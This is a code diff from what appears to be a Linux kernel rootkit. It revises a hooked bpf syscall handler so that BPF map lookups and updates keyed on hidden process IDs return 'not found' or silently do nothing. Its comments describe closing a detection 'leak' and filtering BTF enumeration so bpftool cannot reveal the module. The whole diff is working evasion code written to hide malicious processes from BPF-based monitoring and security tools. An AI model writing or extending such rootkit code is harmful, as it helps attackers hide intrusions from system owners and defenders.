@@ -963,41 +963,23 @@ static notrace asmlinkage long hook_bpf(const struct pt_regs *regs)
      * The helper hooks (bpf_map_lookup_elem/update) only see calls made
      * from BPF programs; the raw syscall path goes straight to
      * map->ops->map_lookup_elem and bypasses them. Intercept the
-     * syscall commands here: resolve the map fd, require key_size==4,
-     * and suppress when the key is a hidden pid (or a hidden child /
-     * thread). */
+     * syscall commands here and read the first 4 bytes of the user
+     * key directly: a hidden pid (or hidden child/thread) key gets
+     * lookup -ENOENT / update silent no-op. No fd resolution — the
+     * syscall-path map fd can fail to resolve under fdget and the
+     * false-positive surface (an unrelated u32 key equal to a hidden
+     * pid) is far smaller than the leak it closes. */
     cmd = (int)regs->di;
     uattr = (union bpf_attr __user *)(unsigned long)regs->si;
     if ((cmd == BPF_MAP_LOOKUP_ELEM || cmd == BPF_MAP_UPDATE_ELEM) && uattr) {
-        u32 map_fd = 0;
         u64 key_ptr = 0;
-        struct fd mf;
-        struct bpf_map *map;
+        u32 kv = 0;
 
-        if (!get_user(map_fd, &uattr->map_fd) &&
-            !get_user(key_ptr, &uattr->key) && key_ptr) {
-            mf = fdget(map_fd);
-            /* 6.12 turned struct fd into { unsigned long word } with the
-             * fd_file() accessor; older kernels expose ->file directly. */
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 12, 0)
-            if (!fd_empty(mf)) {
-                map = fd_file(mf)->private_data;
-#else
-            if (mf.file) {
-                map = mf.file->private_data;
-#endif
-                if (map && map->key_size == sizeof(u32)) {
-                    u32 kv = 0;
-                    if (!get_user(kv, (u32 __user *)(unsigned long)key_ptr) &&
-                        kv > 0 && kv < PID_MAX_VALUE &&
-                        should_hide_any_pid_by_int((int)kv)) {
-                        fdput(mf);
-                        return cmd == BPF_MAP_LOOKUP_ELEM ? -ENOENT : 0;
-                    }
-                }
-                fdput(mf);
-            }
-        }
+        if (!get_user(key_ptr, &uattr->key) && key_ptr &&
+            !get_user(kv, (u32 __user *)(unsigned long)key_ptr) &&
+            kv > 0 && kv < PID_MAX_VALUE &&
+            should_hide_any_pid_by_int((int)kv))
+            return cmd == BPF_MAP_LOOKUP_ELEM ? -ENOENT : 0;
     }
 
     /* v8.9 (F7): filter BTF enumeration commands so bpftool btf list
